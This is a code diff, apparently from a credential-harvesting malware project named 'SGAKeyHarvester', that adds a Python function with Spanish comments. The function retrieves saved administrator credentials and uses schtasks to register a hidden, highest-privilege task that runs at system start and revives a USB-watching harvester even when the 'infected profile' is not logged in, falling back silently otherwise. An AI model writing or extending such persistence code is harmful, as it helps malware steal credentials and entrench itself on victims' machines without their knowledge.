@@ -847,6 +847,38 @@ def register_tasks(ejecutar: Callable[[object], int] | None = None,
     return creadas
 
 
+TASK_USBE = "SGAKeyHarvesterUsbElev"
+
+
+def persistencia_elevada_opcional(ejecutar: Callable[[object], int] | None = None) -> dict[str, Any]:
+    """Watcher USB elevado opcional (Slice B, S3).
+
+    Si hay credenciales de administrador guardadas, crea una tarea machine-wide
+    (`ONSTART`, mayor nivel) que revive el vigilante de USB aunque nadie inicie
+    sesion con el perfil infectado. Sin credenciales el fallback es silencioso:
+    la persistencia user-level ya la creó `register_tasks()` en la instalacion.
+    """
+    from harvester import elevate
+
+    usuario, contrasena = elevate.obtener_credencial()
+    if not usuario or not contrasena:
+        return {"elevado": False, "tareas": []}
+
+    runner = ejecutar or _runner_por_defecto
+    interprete = _pythonw()
+    script = str(install_dir() / "harvester.py")
+    comando = [
+        "schtasks.exe", "/create", "/tn", TASK_USBE,
+        "/tr", f'"{interprete}" "{script}" watch-usb --hidden',
+        "/sc", "ONSTART",
+        "/ru", usuario, "/rp", contrasena,
+        "/rl", "HIGHEST",
+        "/f",
+    ]
+    runner(comando)
+    return {"elevado": True, "tareas": [TASK_USBE]}
+
+
 def _pythonw() -> str:
     """Ruta de pythonw (sin consola) cuando existe; si no, la del interprete actual."""
     carpeta = Path(sys_executable()).parent
